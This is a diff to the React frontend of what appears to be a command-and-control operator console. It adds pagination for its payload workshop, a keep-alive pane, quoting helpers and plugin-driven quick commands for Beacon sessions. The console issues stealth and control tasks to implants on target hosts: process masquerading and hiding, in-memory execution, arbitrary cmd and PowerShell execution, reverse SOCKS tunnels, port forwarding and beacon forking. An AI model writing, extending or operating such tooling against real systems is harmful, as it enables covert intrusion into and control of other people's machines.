+  useEffect(() => { if (payloadPage !== payloadCurrentPage) setPayloadPage(payloadCurrentPage) }, [payloadPage, payloadCurrentPage])
+  useEffect(() => { setPayloadPageInput(String(payloadCurrentPage)) }, [payloadCurrentPage])
   const typeLabel = (value) => value === 'registration' ? '注册载荷' : value === 'onetime' ? '一次性载荷' : '阶段二载荷'
   const formatExpiry = (value) => Number(value || 0) > 0 ? new Date(Number(value) * 1000).toLocaleString() : '无限'
   const chooseType = (value) => {
@@ -1140,7 +1386,7 @@ function Payloads({ listeners, embedded = false }) {
   <div className="file-section-gap" />
   <Panel title="活动载荷" eyebrow={`ACTIVE PAYLOADS / ${activePayloads.length}`} right={<button className="ghost" onClick={loadActive}>刷新</button>}>
     <div className="payload-active-list">
-      {activePayloads.map(item => <div className="payload-active-row" key={`${item.id}:${item.token || ''}`}>
+      {pagedActivePayloads.map(item => <div className="payload-active-row" key={`${item.id}:${item.token || ''}`}>
         <div><strong>{item.name || '未命名载荷'}</strong><small>{typeLabel(item.payload_type || 'stage2')} · {item.protocol || '—'} · {item.id}</small></div>
         <code>{String(item.token || '').slice(0, 10)}{item.token ? '…' : ''}</code>
         <span className="micro">TTL: {formatExpiry(item.expires_at)}</span>
@@ -1148,10 +1394,38 @@ function Payloads({ listeners, embedded = false }) {
       </div>)}
       {!activePayloads.length && <div className="empty">当前没有活动载荷。注册载荷和一次性载荷都会出现在这里；重启服务或撤销/过期后会清空。</div>}
     </div>
+    <div className="access-pagination payload-pagination">
+      <div className="access-page-summary">第 <strong>{payloadCurrentPage}</strong> / {payloadPageCount} 页 · 共 {activePayloads.length} 条 · 本页 {pagedActivePayloads.length} 条</div>
+      <label className="access-page-size">每页<select value={payloadPageSize} onChange={e => setPayloadPageSize(Number(e.target.value))}>{[10, 20, 50, 100, 200, 500, 1000].map(size => <option value={size} key={size}>{size}</option>)}</select>条</label>
+      <div className="access-page-nav">
+        <button className="access-page-btn" onClick={() => setPayloadPage(Math.max(1, payloadCurrentPage - 1))} disabled={payloadCurrentPage <= 1}>上一页</button>
+        {payloadPageItems.map(item => item.type === 'gap'
+          ? <span className="access-page-gap" key={item.key}>…</span>
+          : <button key={item.key} className={`access-page-btn ${item.page === payloadCurrentPage ? 'active' : ''}`} onClick={() => setPayloadPage(item.page)}>{item.page}</button>)}
+        <button className="access-page-btn" onClick={() => setPayloadPage(Math.min(payloadPageCount, payloadCurrentPage + 1))} disabled={payloadCurrentPage >= payloadPageCount}>下一页</button>
+      </div>
+      <div className="access-page-jump">
+        <span>跳至</span>
+        <input type="number" min="1" max={payloadPageCount} value={payloadPageInput} onChange={e => setPayloadPageInput(e.target.value)} onKeyDown={e => { if (e.key === 'Enter') { e.preventDefault(); jumpPayloadPage(payloadPageInput) } }} />
+        <button className="access-page-btn" onClick={() => jumpPayloadPage(payloadPageInput)}>跳转</button>
+      </div>
+    </div>
   </Panel>
   </>
   if (embedded) return <section className="overview-module"><div className="overview-module-head"><div><div className="eyebrow">PAYLOAD WORKSHOP</div><h2>载荷工坊</h2></div></div>{msg && <Banner text={msg} />}{body}</section>
   return <div className="page"><header className="page-head"><div><div className="eyebrow">PAYLOAD WORKSHOP</div><h1>载荷工坊</h1><p>支持注册载荷与一次性载荷的生成、活动列表、查看、轮换、TTL 与撤销。</p></div></header>{msg && <Banner text={msg} />}{body}</div>
+}
+
+function unwrapQuotedValue(value) {
+  let text = String(value ?? '').trim()
+  if (text.length >= 2) {
+    const first = text[0]
+    const last = text[text.length - 1]
+    if ((first === "'" && last === "'") || (first === '"' && last === '"') || (first === '`' && last === '`')) {
+      text = text.slice(1, -1).trim()
+    }
+  }
+  return text
 }
 
 function parseCommandLine(line) {
@@ -1223,7 +1497,7 @@ function commandArgs(cmdline, defaultPath) {
     return { cmd, args }
   }
   if (['masquerade', 'lmasquerade', 'wmasquerade', 'processhide', 'lprocesshide', 'wprocesshide'].includes(cmd)) {
-    args.new_name = rawRest.trim()
+    args.new_name = unwrapQuotedValue(rawRest)
     return { cmd, args }
   }
   if (cmd === 'fork' || cmd === 'lfork' || cmd === 'wfork') {
@@ -1532,11 +1806,12 @@ function isDocumentVisible() {
   return typeof document === 'undefined' || !document.hidden
 }
 
-async function waitTask(taskId, onUpdate) {
+async function waitTask(taskId, onUpdate, options = {}) {
   let current = null
   let lastStatus = ''
-  const deadline = Date.now() + 300000
-  while (Date.now() < deadline) {
+  const timeoutMs = options.timeoutMs === undefined ? 300000 : Number(options.timeoutMs || 0)
+  const deadline = timeoutMs > 0 ? Date.now() + timeoutMs : 0
+  while (!deadline || Date.now() < deadline) {
     await new Promise(r => setTimeout(r, 1000))
     // Pause task polling while the browser tab is hidden; continue when visible.
     if (!isDocumentVisible()) continue
@@ -1555,6 +1830,41 @@ async function runTaskAndWait(beaconId, plugin, args = {}, onUpdate) {
   onUpdate?.({ ...task, phase: 'created' })
   return waitTask(task.id, onUpdate)
 }
+
+const KeepAlivePane = React.memo(function KeepAlivePane({ active, children, baseClass = 'persistent-page', className = '' }) {
+  const activeRef = useRef(active)
+  const scrollPositionsRef = useRef(new Map())
+  activeRef.current = active
+  useLayoutEffect(() => {
+    if (!active) return undefined
+    const restore = () => {
+      scrollPositionsRef.current.forEach((position, element) => {
+        if (!element || !element.isConnected) return
+        if (typeof element.scrollTop === 'number' && Math.abs(element.scrollTop - position.top) > 0.5) element.scrollTop = position.top
+        if (typeof element.scrollLeft === 'number' && Math.abs(element.scrollLeft - position.left) > 0.5) element.scrollLeft = position.left
+      })
+    }
+    let frame = null
+    let timer = null
+    if (typeof window !== 'undefined' && typeof window.requestAnimationFrame === 'function') {
+      frame = window.requestAnimationFrame(restore)
+      timer = window.setTimeout(restore, 60)
+    } else {
+      restore()
+    }
+    return () => {
+      if (frame !== null && typeof window !== 'undefined') window.cancelAnimationFrame(frame)
+      if (timer !== null && typeof window !== 'undefined') window.clearTimeout(timer)
+    }
+  }, [active])
+  const rememberScroll = (event) => {
+    if (!activeRef.current) return
+    const target = event.target
+    if (!target || target.nodeType !== 1 || typeof target.scrollTop !== 'number') return
+    scrollPositionsRef.current.set(target, { top: target.scrollTop, left: target.scrollLeft })
+  }
+  return <div className={`${baseClass} ${active ? 'active' : ''} ${className}`.trim()} onScrollCapture={rememberScroll}>{children}</div>
+})
 
 function LineFilter({ entries, filter, setFilter, nextFilter, setNextFilter }) {
   const [pattern, setPattern] = useState('')
@@ -1614,6 +1924,39 @@ function shellQuote(value) {
   return `'${String(value ?? '').replace(/'/g, "'\\''")}'`
 }
 
+function windowsQuote(value) {
+  const text = String(value ?? '')
+  if (!text) return '""'
+  if (!/[\s"&|<>^]/.test(text)) return text
+  return '"' + text.replace(/(\\*)"/g, '$1$1\\"').replace(/(\\+)$/, '$1$1') + '"'
+}
+
+function quoteQuickValue(value, quote, platform) {
+  const text = String(value ?? '')
+  if (!text || quote === 'none') return text
+  if (quote === 'posix') return shellQuote(text)
+  if (quote === 'windows') return windowsQuote(text)
+  if (platform === 'windows') return windowsQuote(text)
+  return shellQuote(text)
+}
+
+function buildQuickTemplateCommand(item, values, platform, cwd) {
+  let command = String(item.template || item.command || '')
+  for (const param of item.params || []) {
+    let value = values[param.key]
+    if (param.type === 'checkbox') value = value ? 'true' : ''
+    const raw = String(value ?? '').trim()
+    const effective = raw === '' && param.default_from === 'cwd' ? String(cwd || '.') : raw
+    let replacement = ''
+    if (effective !== '' || !param.omit_if_empty) {
+      const quoted = quoteQuickValue(effective, param.quote || 'auto', platform)
+      replacement = `${param.prefix || ''}${quoted}${param.suffix || ''}`
+    }
+    command = command.split(`{${param.name}}`).join(replacement)
+  }
+  return command.replace(/\s+/g, ' ').trim()
+}
+
 function BeaconConsole({ beacon, plugins, listeners, onBack }) {
   const [tab, setTab] = useState('terminal')
   const [beaconInfo, setBeaconInfo] = useState(beacon)
@@ -1643,6 +1986,7 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
   const [fileActionEntry, setFileActionEntry] = useState(null)
   const [outputs, setOutputs] = useState([])
   const [taskHistory, setTaskHistory] = useState([])
+  const [clearedTaskIds, setClearedTaskIds] = useState(() => new Set())
   const [queueMsg, setQueueMsg] = useState('')
   const [stopBusy, setStopBusy] = useState(false)
   const [input, setInput] = useState('')
@@ -1653,6 +1997,7 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
   const [filter, setFilter] = useState({ pattern: '', mode: 'off' })
   const [nextFilter, setNextFilter] = useState('')
   const [busy, setBusy] = useState(false)
+  const [pySubmitting, setPySubmitting] = useState(false)
   const terminalRef = useRef(null)
   const terminalScrollRef = useRef({ top: 0, follow: true })
   const currentPathRef = useRef(path)
@@ -1678,7 +2023,7 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
   const pluginNames = useMemo(() => {
     const prefix = beacon.platform === 'windows' ? 'w' : 'l'
     const base = plugins.filter(p => p.kind === 'implant' && p.platform === beacon.platform).flatMap(p => p.commands?.length ? p.commands : [p.name]).map(name => name.startsWith(prefix) && name.length > 1 ? name.slice(1) : name)
-    return [...new Set(['help', 'proxy start', 'proxy stop', 'proxy info', 'socks start', 'socks stop', 'socks info', ...base])]
+    return [...new Set(['help', 'clear', 'socks start', 'socks stop', 'socks status', ...base])]
   }, [plugins, beacon.platform])
   const suggestions = useMemo(() => {
     const trimmed = input.trim()
@@ -1694,14 +2039,14 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
     return res.json()
   }
   const loadHistory = useCallback(async () => {
-    const data = await localFetch('/api/local/history?limit=300')
+    const data = await localFetch('/api/local/history?limit=2000')
     const items = data.items || []
     setHistoryEntries(items)
     setHistory(items.map(item => item.command))
   }, [])
   const loadTaskHistory = useCallback(async () => {
     try {
-      const tasks = await action('task.list', { beacon_id: beacon.id, limit: 30, compact: true, output_limit: 200 })
+      const tasks = await action('task.list', { beacon_id: beacon.id, limit: 30, compact: true, output_limit: 0 })
       setTaskHistory((tasks || []).reverse())
     } catch { /* transient refresh errors are shown by the main app */ }
   }, [beacon.id])
@@ -1748,7 +2093,7 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
   }, [beacon.id])
   useEffect(() => {
     loadBeaconInfo()
-    const id = setInterval(() => { if (isDocumentVisible()) loadBeaconInfo() }, 10000)
+    const id = setInterval(() => { if (isDocumentVisible()) loadBeaconInfo() }, 1000)
     return () => clearInterval(id)
   }, [loadBeaconInfo])
   const updateBeaconSetting = (key, value) => {
@@ -2266,6 +2611,17 @@ except Exception as exc:
     const parts = item.status ? item.status.split(' → ') : []
     return parts.includes(status) ? item : { ...item, status: [...parts, status].join(' → ') }
   }))
+  const isActiveTaskEntry = (entry) => Boolean(entry?.taskId && !entry.history && !/(已完成|执行完成|执行失败|执行取消|等待超时|取消请求已发送)/.test(String(entry.status || '')))
+  const cancelTrackedTask = async (entry) => {
+    if (!entry?.taskId) return
+    try {
+      await action('task.cancel', { task_id: entry.taskId })
+      updateTaskStatus(entry.id, '取消请求已发送')
+      updateOutput(entry.id, `${entry.output ? `${entry.output}\n` : ''}已发送取消请求，等待 Beacon 终止任务…`)
+    } catch (err) {
+      updateOutput(entry.id, `${entry.output ? `${entry.output}\n` : ''}取消请求失败：${err.message}`)
+    }
+  }
 
   const trackCommandTask = async (entryId, taskRecord) => {
     const taskId = taskRecord?.id || taskRecord?.task_id || ''
@@ -2281,7 +2637,7 @@ except Exception as exc:
         } else if (state.status === 'queued') {
           updateTaskStatus(entryId, `排队中 · ${taskId}`)
         }
-      })
+      }, { timeoutMs: 0 })
       if (done.timedOut) {
         updateTaskStatus(entryId, `等待超时 · ${done.status || 'unknown'}`)
         updateOutput(entryId, 'Beacon 未领取任务，请检查 Beacon 是否在线或回连间隔。')
@@ -2300,9 +2656,29 @@ except Exception as exc:
     }
   }
 
+  const clearTerminal = () => {
+    setClearedTaskIds(prev => {
+      const next = new Set(prev)
+      for (const task of taskHistory) if (task?.id) next.add(task.id)
+      for (const item of outputs) if (item?.taskId) next.add(item.taskId)
+      return next
+    })
+    setOutputs([])
+    setQueueMsg('')
+    terminalScrollRef.current = { top: 0, follow: true }
+  }
+
   const runCommand = async (raw = input) => {
     const cmdline = String(raw || '').trim()
     if (!cmdline) return
+    const firstToken = cmdline.split(/\s+/)[0].toLowerCase()
+    if (firstToken === 'clear' || firstToken === 'cls') {
+      clearTerminal()
+      setInput('')
+      setShowSuggest(false)
+      setHistoryIndex(-1)
+      return
+    }
     const parsed = commandArgs(cmdline, path)
     const cmd = parsed.cmd
     const args = parsed.args
@@ -2344,34 +2720,34 @@ except Exception as exc:
       } catch (err) { updateOutput(entry.id, err.message); updateTaskStatus(entry.id, '下发失败') } finally { setBusy(false) }
       return
     }
-    if (cmd === 'proxy' || cmd === 'socks') {
+    if (cmd.toLowerCase() === 'socks') {
       setBusy(true)
       try {
         const tokens = parseCommandLine(cmdline).tokens
-        const sub = String(tokens[1] || 'info').toLowerCase()
-        let data
+        const sub = String(tokens[1] || 'start').toLowerCase()
         if (sub === 'start') {
-          const rawPort = String(tokens[2] ?? '').trim()
-          const port = rawPort === '' ? 1080 : Number(rawPort)
-          if (!Number.isInteger(port) || port < 1 || port > 65535) {
-            throw new Error('SOCKS5 端口必须是 1..65535 的整数：proxy start <端口> <用户名> <密码>')
+          const result = await action('proxy.beacon.start', { beacon_id: beacon.id })
+          if (result?.task) {
+            updateTaskStatus(entry.id, `SOCKS 反向隧道 · ${result.task.id}`)
+            void trackCommandTask(entry.id, result.task)
+          } else {
+            updateOutput(entry.id, JSON.stringify(result, null, 2))
           }
-          const username = String(tokens[3] || 'socks').trim()
-          const password = String(tokens[4] || '')
-          if (!username || !password) {
-            throw new Error('用法：proxy start <端口> <用户名> <密码>（用户名和密码不能为空）')
-          }
-          data = await action('proxy.start', { beacon_id: beacon.id, port, username, password })
-          if (Number(data?.port) !== port) {
-            throw new Error(`SOCKS5 端口校验失败：请求 ${port}，服务端返回 ${data?.port ?? '—'}`)
-          }
-        } else if (sub === 'stop') data = await action('proxy.stop', {})
-        else data = await action('proxy.info', {})
-        if (data?.status === 'approval_required') updateOutput(entry.id, `需要审批：${data.approval?.id || ''}`)
-        else if (sub === 'start') updateOutput(entry.id, `SOCKS5 已启动\n监听: 0.0.0.0:${data.port}\n用户名: ${data.username}（可用 ${data.username}:<BeaconID> 指定目标 Beacon）\n密码: ${data.password}\n活动会话: ${data.active_sessions || 0}`)
-        else if (sub === 'stop') updateOutput(entry.id, `SOCKS5 已停止\n端口: ${data.port}`)
-        else updateOutput(entry.id, JSON.stringify(data, null, 2))
-      } catch (err) { updateOutput(entry.id, err.message) } finally { setBusy(false) }
+        } else if (sub === 'stop') {
+          const result = await action('proxy.beacon.stop', { beacon_id: beacon.id })
+          updateOutput(entry.id, `SOCKS 反向隧道已停止\nBeacon: ${beacon.id}\n取消任务: ${result?.cancelled_tasks || 0}`)
+          updateTaskStatus(entry.id, '已停止 SOCKS 隧道')
+        } else if (sub === 'status') {
+          const result = await action('proxy.beacon.status', { beacon_id: beacon.id })
+          updateOutput(entry.id, JSON.stringify(result, null, 2))
+          updateTaskStatus(entry.id, '本地查询 · 未下发')
+        } else {
+          throw new Error('用法：socks start | socks stop | socks status')
+        }
+      } catch (err) {
+        updateOutput(entry.id, err.message)
+        updateTaskStatus(entry.id, 'SOCKS 操作失败')
+      } finally { setBusy(false) }
       return
     }
     try {
@@ -2431,30 +2807,49 @@ except Exception as exc:
 
   const sendPython = async () => {
     const source = pyScript.trim()
-    if (!source) return
+    if (!source || pySubmitting) return
     const label = `python ${pyName || 'script'}`
-    const entry = { id: `py-${Date.now()}`, cmd: label, output: '正在创建脚本任务…', status: '' }
-    addOutput(entry); setBusy(true)
-    await recordHistory(label, 'python')
+    const entryId = crypto.randomUUID ? `py-${crypto.randomUUID()}` : `py-${Date.now()}-${Math.random().toString(16).slice(2)}`
+    const entry = { id: entryId, cmd: label, output: '正在创建脚本任务…', status: '' }
+    addOutput(entry)
+    setPySubmitting(true)
+    let tracking = false
     try {
+      try { await recordHistory(label, 'python') } catch { /* local history must not block dispatch */ }
       const task = await action('script.run', { beacon_id: beacon.id, source: pyScript })
       updateOutputTaskId(entry.id, task.id)
       updateTaskStatus(entry.id, `已下发 · ${task.id}`)
       updateOutput(entry.id, '等待 Beacon 回连领取任务…')
+      // Unlock both command execution and Python dispatch as soon as the
+      // script task is created; wait for the result in the background.
+      setPySubmitting(false)
+      tracking = true
+      setParallelTaskCount(count => count + 1)
       const done = await waitTask(task.id, state => {
         if (state.status === 'dispatched') {
           updateTaskStatus(entry.id, `Beacon 已获取任务 · ${task.id}`)
           updateOutput(entry.id, 'Beacon 正在执行脚本…')
+        } else if (state.status === 'queued') {
+          updateTaskStatus(entry.id, `排队中 · ${task.id}`)
         }
-      })
+      }, { timeoutMs: 0 })
       if (done.timedOut) {
         updateTaskStatus(entry.id, `等待超时 · ${done.status || 'unknown'}`)
-        updateOutput(entry.id, 'Beacon 未领取任务，请检查 Beacon 是否在线或回连间隔。')
-      } else {
-        updateTaskStatus(entry.id, `已完成 · ${done.status || 'unknown'}`)
+        updateOutput(entry.id, 'Beacon 未在等待时间内返回脚本结果；脚本可能仍在执行，可继续下发其他命令或脚本。')
+      } else if (done.status === 'succeeded') {
+        updateTaskStatus(entry.id, `已完成 · ${done.status}`)
         updateOutput(entry.id, done.output || done.error || JSON.stringify(done.result || {}))
+      } else {
+        updateTaskStatus(entry.id, `执行失败 · ${done.status || 'unknown'}`)
+        updateOutput(entry.id, done.error || done.output || JSON.stringify(done.result || {}))
       }
-    } catch (err) { updateOutput(entry.id, err.message) } finally { setBusy(false) }
+    } catch (err) {
+      updateOutput(entry.id, err.message)
+      updateTaskStatus(entry.id, '下发失败')
+    } finally {
+      setPySubmitting(false)
+      if (tracking) setParallelTaskCount(count => Math.max(0, count - 1))
+    }
   }
   const savePythonTemplate = async () => {
     setTemplateMsg('')
@@ -2530,9 +2925,15 @@ except Exception as exc:
       ], build: v => `nmap ${shellQuote(v.host || '127.0.0.1')} 22,80,443,445,3389` },
     ] },
     { id: 'tools', label: '工具', items: [
-      { label: beacon.platform === 'windows' ? '直接执行命令（Windows）' : 'Bash 命令', command: 'exec', description: beacon.platform === 'windows' ? 'Windows 默认进程内执行内置命令或直接启动外部程序，不经过 cmd/PowerShell。' : '在目标主机执行一条系统命令。', params: [
-        { key: 'command', label: beacon.platform === 'windows' ? '命令或程序路径' : 'Shell 命令', hint: beacon.platform === 'windows' ? '例如 whoami、dir C:\\ 或 C:\\tools\\app.exe --help；管道/重定向需要显式 shell 参数。' : '原样传递给目标系统 shell，例如 id 或 whoami。', default: beacon.platform === 'windows' ? 'whoami' : 'id' },
-      ], build: v => `exec ${v.command || (beacon.platform === 'windows' ? 'whoami' : 'id')}` },
+      { label: beacon.platform === 'windows' ? '直接执行命令（Windows）' : 'Bash 命令', command: 'exec', description: beacon.platform === 'windows' ? 'Windows 默认进程内执行内置命令或直接 CreateProcess；可选 cmd 或 powershell。' : '在目标主机执行一条系统命令。', params: [
+        { key: 'command', label: beacon.platform === 'windows' ? '命令或程序路径' : 'Shell 命令', hint: beacon.platform === 'windows' ? '例如 whoami、C:\\tools\\app.exe --help 或带引号的 C:\\Program Files\\app.exe；管道/重定向请选择 cmd 或 powershell。' : '原样传递给目标系统 shell，例如 id 或 whoami。', default: beacon.platform === 'windows' ? 'whoami' : 'id' },
+        ...(beacon.platform === 'windows' ? [{ key: 'shell', label: '执行方式', hint: 'direct（默认，直接 CreateProcess）、cmd 或 powershell', default: 'direct' }] : []),
+      ], build: v => {
+        const command = String(v.command || (beacon.platform === 'windows' ? 'whoami' : 'id')).trim()
+        const shell = String(v.shell || '').trim()
+        if (beacon.platform === 'windows' && shell && shell.toLowerCase() !== 'direct') return `exec --shell ${shell} ${command}`
+        return `exec ${command}`
+      } },
       { label: '磁盘使用', command: 'df', description: '查看磁盘空间使用情况。', params: [
         { key: 'path', label: '磁盘路径', hint: '要查询的挂载点或路径。', default: '/' },
       ], build: v => `df ${shellQuote(v.path || '/')}` },
@@ -2575,15 +2976,6 @@ except Exception as exc:
       } },
       { label: '独立 Fork', command: 'fork', description: '派生一个参数完全相同的独立 Beacon 进程；两个进程互不依赖。', params: [] },
     ] },
-    { id: 'proxy', label: '代理', items: [
-      { label: '启动 SOCKS5', command: 'proxy start', description: '在服务端启动按需 SOCKS5 网关，并设置强制用户名/密码认证。', params: [
-        { key: 'proxyPort', label: 'SOCKS5 端口', hint: '服务端监听端口，默认 1080。', default: '1080', type: 'number' },
-        { key: 'proxyUser', label: '用户名', hint: '必须填写，默认 socks；可写成 socks:<BeaconID> 指定目标。', default: 'socks', type: 'text' },
-        { key: 'proxyPass', label: '密码', hint: '必须填写，连接代理时必须提供。', default: '', type: 'text' },
-      ], build: v => `proxy start ${String(v.proxyPort ?? '').trim() || 1080} ${shellQuote(v.proxyUser || '')} ${shellQuote(v.proxyPass || '')}` },
-      { label: '代理状态', command: 'proxy info', description: '查看当前 SOCKS5 网关状态。', params: [] },
-      { label: '停止代理', command: 'proxy stop', description: '停止 SOCKS5 网关。', params: [] },
-    ] },
     { id: 'portfwd', label: '端口转发', items: [
       { label: '启动 TCP 端口转发', command: 'portfwd', description: '载荷监听本地端口，将所有 TCP 流量转发到指定 IP/域名:端口或 URL:端口。', params: [
         { key: 'portfwdPort', label: '监听端口', hint: '载荷端监听的 TCP 端口。', default: '8888', type: 'number' },
@@ -2601,29 +2993,150 @@ except Exception as exc:
       ], build: v => `memexec ${shellQuote(v.memSource || '')}${String(v.memTimeout || '').trim() ? ` --timeout ${Number(v.memTimeout)}` : ''}` },
     ] },
   ]
-  const allQuickItems = quickModules.flatMap(module => module.items.map(item => ({ ...item, moduleLabel: module.label })))
-  const filteredQuickItems = allQuickItems.filter(item => `${item.label} ${item.command} ${item.description}`.toLowerCase().includes(quickSearch.trim().toLowerCase()))
+  const pluginQuickItems = useMemo(() => {
+    const items = []
+    for (const plugin of plugins || []) {
+      if (plugin.kind !== 'implant' || plugin.platform !== beacon.platform) continue
+      for (const quick of plugin.quick || []) {
+        if (!quick || quick.enabled === false) continue
+        const template = String(quick.command_template || '').trim()
+        if (!template) continue
+        const params = (quick.params || []).map(param => {
+          const type = param.type || 'text'
+          const defaultQuote = ['number', 'checkbox', 'select'].includes(type) ? 'none' : 'auto'
+          return {
+            ...param,
+            key: param.name,
+            label: param.label || param.name,
+            type,
+            hint: param.hint || param.description || '',
+            options: Array.isArray(param.options) ? param.options : [],
+            quote: param.quote || defaultQuote,
+            default: param.default ?? (type === 'checkbox' ? false : ''),
+            default_from: param.default_from || '',
+            omit_if_empty: Boolean(param.omit_if_empty),
+            prefix: param.prefix || '',
+            suffix: param.suffix || '',
+            required: Boolean(param.required),
+            taskArg: param.task_arg || param.name,
+          }
+        })
+        items.push({
+          id: `plugin:${plugin.name}:${quick.module || 'other'}:${quick.label}`,
+          module: quick.module || 'other',
+          moduleLabel: quick.module_label || quick.module || '其他',
+          order: Number(quick.order ?? 100),
+          label: quick.label,
+          command: template,
+          template,
+          description: quick.description || '',
+          params,
+          dynamic: true,
+          pluginName: plugin.name,
+          pluginCommand: plugin.commands?.[0] || String(plugin.name || '').split('/').pop(),
+          pluginDisplayName: plugin.display_name || plugin.name,
+          fixedArgs: quick.fixed_args || {},
+          platform: beacon.platform,
+        })
+      }
+    }
+    items.sort((a, b) => {
+      const moduleCompare = String(a.moduleLabel).localeCompare(String(b.moduleLabel), 'zh-CN')
+      if (moduleCompare) return moduleCompare
+      if (a.order !== b.order) return a.order - b.order
+      return String(a.label).localeCompare(String(b.label), 'zh-CN')
+    })
+    return items
+  }, [plugins, beacon.platform])
+  const staticQuickItems = quickModules.flatMap(module => module.items.map(item => ({ ...item, moduleLabel: module.label })))
+  const dynamicQuickKeys = new Set(pluginQuickItems.flatMap(item => {
+    const token = String(item.command || '').trim().split(/\s+/)[0]?.toLowerCase() || ''
+    const label = String(item.label || '').toLowerCase()
+    return [`${token}|${label}`, `${item.module}|${label}`]
+  }))
+  const allQuickItems = [
+    ...pluginQuickItems,
+    ...staticQuickItems.filter(item => {
+      const token = String(item.command || '').trim().split(/\s+/)[0]?.toLowerCase() || ''
+      return !dynamicQuickKeys.has(`${token}|${String(item.label || '').toLowerCase()}`)
+    }),
+  ]
+  const filteredQuickItems = allQuickItems.filter(item => `${item.label} ${item.command} ${item.description} ${item.pluginDisplayName || ''}`.toLowerCase().includes(quickSearch.trim().toLowerCase()))
+  const renderQuickCommand = (item, values) => item.build ? item.build(values) : buildQuickTemplateCommand(item, values, beacon.platform, path)
+  const buildQuickTaskArgs = (item, values) => {
+    const taskArgs = { ...(item.fixedArgs || {}) }
+    for (const param of item.params || []) {
+      let value = values[param.key]
+      if (param.type === 'checkbox') {
+        value = Boolean(value)
+      } else {
+        let text = String(value ?? '').trim()
+        if (['processhide', 'lprocesshide', 'wprocesshide', 'masquerade', 'lmasquerade', 'wmasquerade'].includes(String(item.pluginCommand || '').toLowerCase())) text = unwrapQuotedValue(text)
+        if (!text && param.default_from === 'cwd') text = path || '.'
+        if (text === '' && param.omit_if_empty) continue
+        if (param.type === 'number' && text !== '') {
+          const numeric = Number(text)
+          value = Number.isFinite(numeric) ? numeric : text
+        } else {
+          value = text
+        }
+      }
+      taskArgs[param.taskArg || param.name] = value
+    }
+    return taskArgs
+  }
+  const dispatchQuickTask = async (item, cmdline, taskArgs) => {
+    const entryId = crypto.randomUUID ? `quick-${crypto.randomUUID()}` : `quick-${Date.now()}-${Math.random().toString(16).slice(2)}`
+    const entry = { id: entryId, cmd: cmdline, output: '正在创建任务…', status: '' }
+    addOutput(entry); setInput(''); setShowSuggest(false)
+    try {
+      try { await recordHistory(cmdline, 'quick') } catch { /* local history must not block dispatch */ }
+      const task = await action('task.create', { beacon_id: beacon.id, plugin: item.pluginCommand, args: taskArgs })
+      void trackCommandTask(entryId, task)
+    } catch (err) {
+      updateOutput(entryId, err.message)
+      updateTaskStatus(entryId, '下发失败')
+    }
+  }
   const openQuick = (item) => {
     const defaults = {}
-    for (const param of item.params || []) defaults[param.key] = param.default ?? ''
+    for (const param of item.params || []) {
+      if (param.type === 'checkbox') {
+        defaults[param.key] = Boolean(param.default)
+      } else if (param.default_from === 'cwd' && !param.default) {
+        defaults[param.key] = path || '.'
+      } else {
+        defaults[param.key] = param.default ?? ''
+      }
+    }
     if (!item.params || item.params.length === 0) {
       setQuickDialog(null)
       setTab('terminal')
-      setInput(item.command)
-      runCommand(item.command)
+      const cmdline = renderQuickCommand(item, {})
+      if (item.dynamic) {
+        void dispatchQuickTask(item, cmdline, buildQuickTaskArgs(item, {}))
+      } else {
+        setInput(cmdline)
+        runCommand(cmdline)
+      }
       return
     }
     setQuickDialog(item)
     setQuickValues(defaults)
   }
-  const quickCommand = quickDialog ? (quickDialog.build ? quickDialog.build(quickValues) : quickDialog.command) : ''
+  const quickCommand = quickDialog ? renderQuickCommand(quickDialog, quickValues) : ''
   const executeQuick = () => {
     if (!quickDialog) return
-    const cmdline = quickDialog.build ? quickDialog.build(quickValues) : quickDialog.command
+    const item = quickDialog
+    const cmdline = renderQuickCommand(item, quickValues)
     setQuickDialog(null)
     setTab('terminal')
-    setInput(cmdline)
-    runCommand(cmdline)
+    if (item.dynamic) {
+      void dispatchQuickTask(item, cmdline, buildQuickTaskArgs(item, quickValues))
+    } else {
+      setInput(cmdline)
+      runCommand(cmdline)
+    }
   }
   const treeRows = useMemo(() => {
     const rows = []
@@ -2639,7 +3152,7 @@ except Exception as exc:
     return rows
   }, [entries, fileChildren, expandedDirs])
 
-  const visibleHistory = historyEntries.slice(0, 40)
+  const visibleHistory = historyEntries.slice(0, 2000)
 
   const controlPanel = (<>
     <Panel title="Beacon 信息与回连设置" eyebrow="BEACON CONTROL" className="beacon-info-panel" right={<button className="ghost" onClick={loadBeaconInfo}>刷新信息</button>}>
@@ -2699,7 +3212,7 @@ except Exception as exc:
   </>)
 
   const liveTaskIds = new Set(outputs.map(item => item.taskId).filter(Boolean))
-  const serverHistoryEntries = taskHistory.filter(task => !liveTaskIds.has(task.id)).map(task => ({
+  const serverHistoryEntries = taskHistory.filter(task => !liveTaskIds.has(task.id) && !clearedTaskIds.has(task.id)).map(task => ({
     id: `history-${task.id}`,
     cmd: task.display || task.plugin || task.id,
     output: task.error || task.output || (task.status === 'queued' ? '等待 Beacon 领取任务…' : `任务状态：${task.status}`),
@@ -2750,21 +3263,22 @@ except Exception as exc:
     <header className="page-head"><div><button className="link" onClick={onBack}>← 返回</button><div className="eyebrow">BEACON WORKSPACE</div><h1>{beacon.hostname}<span>_</span></h1><p>{beacon.id} · {beacon.platform} · {beacon.protocol} · {beacon.username} · 回连IP {beacon.remote_ip || beacon.client_ip || '—'}</p></div><Status status={beacon.status} /></header>
     {beaconInfo.status !== 'online' && <Banner text="Beacon 当前离线：任务不会立即执行。请等待心跳恢复后再下发，或重新生成载荷上线。" tone="error" />}
     <div className="workspace-tabs"><button className={tab === 'terminal' ? 'active' : ''} onClick={() => setTab('terminal')}>⌘ 命令界面</button><button className={tab === 'files' ? 'active' : ''} onClick={() => setTab('files')}>▤ 文件编辑界面</button><button className={tab === 'control' ? 'active' : ''} onClick={() => setTab('control')}>◈ Beacon 控制</button></div>
-    {tab === 'terminal' ? <div className="command-workspace">
+    <KeepAlivePane active={tab === 'terminal'} baseClass="beacon-tab-pane">
+    <div className="command-workspace">
       <div className="command-main">
-        <Panel title="命令终端" eyebrow="EXECUTION" right={<span className="micro">{beacon.protocol} · {beacon.platform}</span>} className="terminal-panel">
